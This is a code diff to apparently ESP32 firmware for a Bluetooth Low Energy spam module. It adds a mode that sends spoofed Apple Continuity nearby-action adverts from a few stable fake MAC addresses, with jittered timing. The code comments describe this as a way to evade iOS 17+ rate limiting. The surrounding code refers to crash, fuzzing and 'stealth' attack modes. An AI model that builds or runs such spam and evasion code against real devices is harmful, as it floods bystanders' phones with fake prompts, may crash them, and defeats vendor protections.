@@ -38,6 +38,7 @@ static TaskHandle_t      s_task    = nullptr;
 static volatile uint8_t  s_intervalMs   = 20;   // 5..250
 static volatile uint8_t  s_macHold      = 1;    // ads per NRPA address
 static volatile uint8_t  s_appleVariant = 3;    // 0 prox01 · 1 prox07 · 2 action · 3 cycle
+static volatile uint8_t  s_actionCode   = 0;    // 0 = round-robin all actions; nonzero = fixed code (banner-vs-card research)
 static volatile uint16_t s_dwellMs      = 0;    // stealth: ms one identity is on air (0 = interleave)
 
 // Duty-cycle pacing (long-run sustain): advertise for s_burstSec, then go radio-silent for
@@ -163,9 +164,9 @@ static int mkAppleProx(uint8_t* p, uint8_t prefixWant) {
     return i;                    // 31
 }
 
-static int mkAppleAction(uint8_t* p) {
-    static uint8_t ix = 0;
-    uint8_t action = APPLE_ACTIONS[ix++ % COUNTOF(APPLE_ACTIONS)];   // round-robin
+// Build a nearby-action advert for a SPECIFIC action code (shared by the round-robin
+// path and the fixed-cast scheduler).
+static int mkAppleActionCode(uint8_t* p, uint8_t action) {
     uint8_t flag = 0xC0;
     if (action == 0x20 && (esp_random() & 1)) flag--;        // more spam for Join AppleTV
     if (action == 0x09 && (esp_random() & 1)) flag = 0x40;   // glitched Setup New Device
@@ -179,6 +180,13 @@ static int mkAppleAction(uint8_t* p) {
     p[i++] = action;
     p[i++] = rnd8(); p[i++] = rnd8(); p[i++] = rnd8();  // auth tag
     return i;                    // 11
+}
+
+static int mkAppleAction(uint8_t* p) {
+    static uint8_t ix = 0;
+    // Fixed code (banner-vs-card research) when set, else round-robin every action.
+    uint8_t action = s_actionCode ? s_actionCode : APPLE_ACTIONS[ix++ % COUNTOF(APPLE_ACTIONS)];
+    return mkAppleActionCode(p, action);
 }
 
 static int mkAppleCrash(uint8_t* p) {
@@ -335,6 +343,26 @@ static RollSlot s_roll[ROLL_MAX_STAGE];
 static uint8_t  s_rollStage        = 3;      // cast members on air at once (<=4 stays clean)
 static volatile uint32_t s_rollCooldownMs = 45000;  // per-model re-show window (measured ~30-45s)
 static uint32_t s_rollLastSeen[COUNTOF(ROLL_POOL)];  // millis a model last left/entered the stage
+
+// ── Apple fixed-cast (0x0C) ─ small set of STABLE-MAC Continuity "devices" ───────
+// Each slot holds a fixed address for its lifetime and fires ONE action code; when
+// its show-budget runs out it retires — fresh address + next action code rotates in.
+// Looks like a few real nearby Apple devices appearing/leaving, not a MAC-churn storm.
+struct AppleSlot { uint8_t addr[6]; uint8_t actIdx; uint8_t showsLeft; };
+static AppleSlot s_apple[ROLL_MAX_STAGE];
+static uint8_t   s_appleCast   = 3;   // devices on air at once (tune via macHold)
+static uint8_t   s_appleActNext = 0;  // next APPLE_ACTIONS index to hand to a retiring slot
+static void appleFixedInit(uint8_t cast) {
+    if (cast < 1) cast = 1;
+    if (cast > ROLL_MAX_STAGE) cast = ROLL_MAX_STAGE;
+    s_appleCast = cast; s_appleActNext = 0;
+    for (uint8_t i = 0; i < cast; i++) {
+        for (int b = 0; b < 6; b++) s_apple[i].addr[b] = rnd8();
+        s_apple[i].addr[5] |= 0xC0;                              // random-static
+        s_apple[i].actIdx    = s_appleActNext++ % COUNTOF(APPLE_ACTIONS);
+        s_apple[i].showsLeft = ROLL_SHOWS;
+    }
+}
 
 // Pick a genuine model that is NOT currently on stage and NOT seen within the cooldown window.
 // Among all cooled, off-stage candidates choose at random (no periodicity); if none has cooled
@@ -605,6 +633,42 @@ void BleSpamModule::task(void*) {
             continue;
         }
 
+        // APPLE FIXED-CAST (0x0C): aired like the Fast Pair rolling path, but each slot airs an
+        // Apple nearby-action with its OWN fixed address held across the dwell — a few persistent
+        // "devices" instead of a new MAC every ad. On a dwell boundary we rotate slots; a spent
+        // slot retires with a fresh address + the next action code. Tests whether iOS 17+ caps on
+        // MAC churn (then this bypasses it) or a hard global limit (then it won't).
+        if (s_attack == ATTACK_APPLE_FIXED) {
+            if (s_appleCast == 0) { vTaskDelay(pdMS_TO_TICKS(50)); continue; }
+            if ((int32_t)(millis() - nextSwitch) >= 0) {       // dwell boundary → switch identity
+                curIdx = (uint8_t)((curIdx + 1) % s_appleCast);
+                AppleSlot& ns = s_apple[curIdx];
+                if (ns.showsLeft == 0) {                        // spent → fresh identity + next action
+                    for (int b = 0; b < 6; b++) ns.addr[b] = rnd8();
+                    ns.addr[5] |= 0xC0;
+                    ns.actIdx    = s_appleActNext++ % COUNTOF(APPLE_ACTIONS);
+                    ns.showsLeft = ROLL_SHOWS;
+                } else {
+                    ns.showsLeft--;
+                }
+                uint32_t base = s_dwellMs ? s_dwellMs : 4000;   // default 4 s dwell
+                uint32_t jit  = base / 2 + (esp_random() % base);   // 0.5x..1.5x
+                nextSwitch = millis() + jit;
+            }
+            AppleSlot& d = s_apple[curIdx];
+            int len = mkAppleActionCode(buf, APPLE_ACTIONS[d.actIdx]);
+            ble_gap_adv_stop();
+            ble_hs_id_set_rnd(d.addr);                          // SAME fixed address all window
+            if (ble_gap_adv_set_data(buf, len) == 0 &&
+                ble_gap_adv_start(BLE_OWN_ADDR_RANDOM, NULL, BLE_HS_FOREVER, &pr, NULL, NULL) == 0) {
+                s_packets++;
+            }
+            n++;
+            uint8_t jiv = (uint8_t)(iv - iv / 4 + (esp_random() % (iv / 2 + 1)));  // ±25% cadence
+            vTaskDelay(pdMS_TO_TICKS(jiv < 5 ? 5 : jiv));
+            continue;
+        }
+
         // CRASH-HUNT: malformed Continuity, each packet echoed over serial for repro.
         if (s_attack == ATTACK_FUZZ) {
             int flen = mkFuzz(buf, s_appleVariant);
@@ -639,7 +703,7 @@ void BleSpamModule::task(void*) {
 
 // ── lifecycle / getters ──────────────────────────────────────────────────────
 bool BleSpamModule::start(uint8_t attack) {
-    if (attack < ATTACK_APPLE || attack > ATTACK_FASTPAIR_WATCH_FIXED) return false;
+    if (attack < ATTACK_APPLE || attack > ATTACK_APPLE_FIXED) return false;
     if (s_running) stop();
     if (SpamModule::isRunning()) SpamModule::stop();   // one BLE broadcaster on the shared radio
     if (attack == ATTACK_FASTPAIR_REAL)                                   // earbud fixed cast
@@ -654,6 +718,8 @@ bool BleSpamModule::start(uint8_t attack) {
         s_rollPool = FASTPAIR_WATCH; s_rollPoolN = (uint16_t)COUNTOF(FASTPAIR_WATCH);
         rollInit(s_macHold);
     }
+    if (attack == ATTACK_APPLE_FIXED)                                    // Apple stable-MAC fixed cast
+        appleFixedInit(s_macHold);                                       // macHold = cast size (<=8)
     if (attack == ATTACK_FUZZ) {
         s_fuzzSeed = esp_random(); if (s_fuzzSeed == 0) s_fuzzSeed = 1;  // new coverage each run
         s_fuzzState = s_fuzzSeed; s_fuzzIdx = 0;                         // seed echoed per packet for replay
@@ -691,6 +757,11 @@ void BleSpamModule::setTuning(uint8_t intervalMs, uint8_t macHold, uint8_t apple
     if (appleVariant <= 3) s_appleVariant = appleVariant;
     ESP_LOGI(TAG, "tuning: interval=%ums macHold=%u appleVariant=%u",
              s_intervalMs, s_macHold, s_appleVariant);
+}
+
+void BleSpamModule::setActionCode(uint8_t c) {
+    s_actionCode = c;   // 0 restores round-robin; nonzero pins one Continuity action (banner/card research)
+    ESP_LOGI(TAG, "actionCode=0x%02X", c);
 }
 
 void BleSpamModule::setDwellSec(uint8_t s) {
